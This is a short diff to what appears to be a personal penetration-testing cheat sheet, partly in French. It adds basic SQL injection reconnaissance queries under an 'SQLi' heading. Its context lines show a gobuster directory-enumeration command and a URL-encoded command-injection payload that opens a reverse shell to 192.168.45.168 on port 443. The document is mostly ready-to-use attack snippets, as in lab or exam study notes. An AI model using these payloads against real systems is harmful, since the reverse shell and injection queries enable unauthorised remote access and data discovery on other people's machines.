@@ -98,3 +98,11 @@ exemple = ";bash -c "sh+-i+>%26+/dev/tcp/192.168.45.168/443+0>%261" %23
 Gobuster
 Exemple : 
 gobuster dir -u http://target -w /usr/share/seclists/Discovery/Web-Content/common.txt 
+
+
+
+
+SQLi
+select system_user();
+select version ();
+show databases;
